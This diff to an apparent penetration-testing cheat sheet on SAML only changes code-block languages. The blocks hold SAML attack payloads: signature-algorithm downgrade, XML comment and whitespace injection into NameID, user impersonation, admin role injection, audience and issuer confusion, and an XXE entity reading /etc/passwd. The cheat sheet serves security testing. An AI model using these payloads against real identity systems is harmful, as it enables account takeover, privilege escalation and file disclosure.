@@ -46,13 +46,13 @@ SAMLResponse=PHNhbWxwOlJlc3BvbnNl...  (base64 in POST body)
 {% endcode %}
 
 {% code title="Decode and pretty-print a POST-binding SAMLResponse to read the raw assertion XML." overflow="wrap" %}
-```text
+```bash
 echo 'SAMLResponse_value' | base64 -d | xmllint --format -
 ```
 {% endcode %}
 
 {% code title="HTTP-Redirect binding" overflow="wrap" %}
-```text
+```bash
 python3 -c "import sys,base64,zlib,urllib.parse as u;print(zlib.decompress(base64.b64decode(u.unquote(sys.argv[1])),-15).decode())" '$SAMLRequest'
 ```
 {% endcode %}
@@ -64,7 +64,7 @@ https://sp.example.com/saml/metadata  •  https://idp.example.com/metadata
 {% endcode %}
 
 {% code title="Extract the embedded signing cert from metadata or the KeyInfo block; wrap in PEM headers and inspect with openssl x509 -text to map the key used for verification." overflow="wrap" %}
-```text
+```xml
 <ds:X509Certificate> ... </ds:X509Certificate>
 ```
 {% endcode %}
@@ -106,7 +106,7 @@ Strip Signature from Assertion but keep Response signature, then mutate assertio
 {% endcode %}
 
 {% code title="Algorithm downgrade" overflow="wrap" %}
-```text
+```xml
 <ds:SignatureMethod Algorithm="http://www.w3.org/2000/09/xmldsig#rsa-sha1"/>
 ```
 {% endcode %}
@@ -184,13 +184,13 @@ XSW8: place the original signed Assertion inside an <Object> child of the Signat
 <summary>Comment &amp; Canonicalization Injection</summary>
 
 {% code title="Comment truncation" overflow="wrap" %}
-```text
+```xml
 <saml:NameID>admin<!---->@victim.com</saml:NameID>
 ```
 {% endcode %}
 
 {% code title="Same primitive aimed at libraries that return the LAST text node — order the comment so your value survives extraction while the signed text stays intact." overflow="wrap" %}
-```text
+```xml
 <saml:NameID>attacker@evil.com<!-- -->admin@victim.com</saml:NameID>
 ```
 {% endcode %}
@@ -208,7 +208,7 @@ Add a comment node anywhere inside a signed element and re-test login
 {% endcode %}
 
 {% code title="Whitespace-handling mismatch between C14N (preserves) and application trim/normalize logic can shift which identity is asserted." overflow="wrap" %}
-```text
+```xml
 <saml:NameID> admin@victim.com </saml:NameID>  (leading/trailing whitespace)
 ```
 {% endcode %}
@@ -226,25 +226,25 @@ Mixed-content: <saml:NameID>vic<x/>tim</saml:NameID>
 <summary>Assertion Tampering &amp; Validation Flaws</summary>
 
 {% code title="Change the subject NameID to impersonate any user. Only works once signature coverage over the assertion is broken (see stripping/XSW)." overflow="wrap" %}
-```text
+```xml
 <saml:NameID>victim@target.com</saml:NameID>  (after stripping/wrapping the signature)
 ```
 {% endcode %}
 
 {% code title="Privilege escalation: add or change role/group/isAdmin attributes the SP maps to authorization." overflow="wrap" %}
-```text
+```xml
 <saml:Attribute Name="role"><saml:AttributeValue>admin</saml:AttributeValue></saml:Attribute>
 ```
 {% endcode %}
 
 {% code title="Widen the validity window. Test whether the SP enforces NotBefore/NotOnOrAfter at all — expired assertions often still log you in." overflow="wrap" %}
-```text
+```xml
 <saml:Conditions NotBefore="2000-01-01T00:00:00Z" NotOnOrAfter="2099-01-01T00:00:00Z">
 ```
 {% endcode %}
 
 {% code title="Audience restriction bypass: if AudienceRestriction is unchecked, an assertion minted for a different SP is accepted (token re-use across SPs)." overflow="wrap" %}
-```text
+```xml
 <saml:Audience>https://attacker-sp.example.com</saml:Audience>
 ```
 {% endcode %}
@@ -274,7 +274,7 @@ Duplicate <saml:Attribute Name="email"> with two values; keep one signed
 <summary>IdP Confusion, Replay &amp; XXE</summary>
 
 {% code title="Issuer/cert binding" overflow="wrap" %}
-```text
+```xml
 <saml:Issuer>https://attacker-idp.example.com</saml:Issuer>
 ```
 {% endcode %}
@@ -298,7 +298,7 @@ Forge or omit InResponseTo to match an attacker-initiated AuthnRequest
 {% endcode %}
 
 {% code title="XXE pre-validation" overflow="wrap" %}
-```text
+```xml
 <?xml version="1.0"?><!DOCTYPE samlp:Response [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>...&xxe;...
 ```
 {% endcode %}
